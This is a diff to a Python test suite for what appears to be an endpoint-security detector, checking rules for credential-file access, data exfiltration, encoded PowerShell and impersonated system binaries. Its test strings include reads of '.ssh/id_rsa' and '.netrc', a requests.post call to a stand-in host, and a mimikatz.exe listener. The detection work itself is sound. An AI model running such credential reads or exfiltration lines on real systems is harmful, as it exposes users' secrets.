@@ -486,7 +486,9 @@ class NoiseTest(Base):
         listed = "SKIP = frozenset(('id_rsa', '.netrc'))\nok = lambda n: n not in SKIP\n"
         self.assertEqual(ids(listed), {"nombra_claves"})
         self.assertIn("PY-022", self.fired("script_execution", "", Indicators="nombra_claves"))
-        for more in ("print(open('/home/a/.ssh/id_rsa').read())", "for n in SKIP: print(open(n).read())", "SKIP = other", "x = {open('.netrc').read()}"):
+        self.assertEqual(ids(listed.split("\n")[0]), {"lee_credenciales"})  # no se sabe para qué la usa
+        self.assertEqual(ids(listed + "def f(n):\n    if n in SKIP:\n        return True"), {"nombra_claves"})
+        for more in ("print(open('/home/a/.ssh/id_rsa').read())", "if n in SKIP: shutil.copy(n, d)", "def f(n):\n    if n in SKIP:\n        return open(n).read()", "for n in SKIP: print(open(n).read())", "SKIP = other", "x = {open('.netrc').read()}"):
             with self.subTest(more):
                 self.assertIn("lee_credenciales", ids(listed + more))
         self.assertIn("robo_y_envio", ids(listed + "import requests\nrequests.post('http://x.example', data=b'')"))
@@ -650,10 +652,11 @@ class CollectorTest(Base):
         c.handle({"t": "snap", "tcp": ["0.0.0.0|4444|0.0.0.0|0|2|60", "127.0.0.1|5555|127.0.0.1|8890|5|60"], "udp": ["0.0.0.0|53|60"], "pids": [60]})
         self.assertEqual({k: v["name"] for k, v in c.proxy_clients.items()}, {5555: "mimikatz.exe"})
         # El ayudante de la respuesta queda exento una vez, y solo con su orden exacta; un número reutilizado deja de ser nuestro
+        c.on_proc({**base, "pid": 50, "name": "powershell.exe", "path": r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe", "cmd": "agente"})
         shell, order = r"C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe", r"-File D:\a b\windows_respond.ps1 -Mark ab"
         c.helpers = {order: time.time() + 30}
         helper = {**base, "name": "powershell.exe", "path": shell, "cmd": f'"{shell}" -File "D:\\a b\\windows_respond.ps1" -Mark ab'}
-        for pid, change, own in ((70, {"cmd": "powershell -enc AAAA ab"}, False), (71, {"path": r"C:\x\powershell.exe"}, False), (72, {}, True), (73, {}, False), (72, {"cmd": "otro"}, False), (50, {"cmd": "agente"}, True)):
+        for pid, change, own in ((70, {"cmd": "powershell -enc AAAA ab"}, False), (71, {"path": r"C:\x" + shell[2:]}, False), (72, {}, True), (73, {}, False), (72, {"cmd": "otro"}, False), (50, {"cmd": "agente"}, True)):
             c.on_proc({**helper, "pid": pid, "mine": False, **change})
             self.assertEqual(pid in t.own_pids, own, (pid, change))
         log = {"t": "log", "channel": "Microsoft-Windows-Windows Defender/Operational", "id": 5001, "rec": 10, "pid": 1, "provider": "x", "ts": time.time(), "fields": {}}
@@ -922,6 +925,7 @@ class ProtectedTest(Base):
         with self.assertRaisesRegex(Refused, "TollWatch"):
             names((9, 1, r"C:\x\powershell.exe"))
         self.assertEqual(names((5, 1, r"C:\Users\x\explorer.exe")), ["explorer.exe"])  # se hace pasar por el del sistema
+        self.assertEqual(names((5, 1, r"C:\Windows\System32\otra\svchost.exe")), ["svchost.exe"])
         self.assertEqual(names((5, 1, r"C:\x\a.exe"), (6, 5, r"C:\x\b.exe"), (7, 5, r"C:\Windows\System32\svchost.exe"), (9, 5, r"C:\x\c.exe"), (8, 1, r"C:\x\d.exe")), ["a.exe", "b.exe"])
         self.assertEqual([in_system(x) for x in (r"C:\Windows\a", "/mnt/c/Program Files (x86)/a", "/usr/bin/a", "/home/a/usr/bin/a", r"D:\juegos\a", "/mnt/d/a", r"Z:\Windows\explorer.exe", r"C:\Windows\Temp\svchost.exe",
                                                          r"C:\Windows\System32\spool\drivers\color\a.exe")], [True] * 3 + [False] * 6)
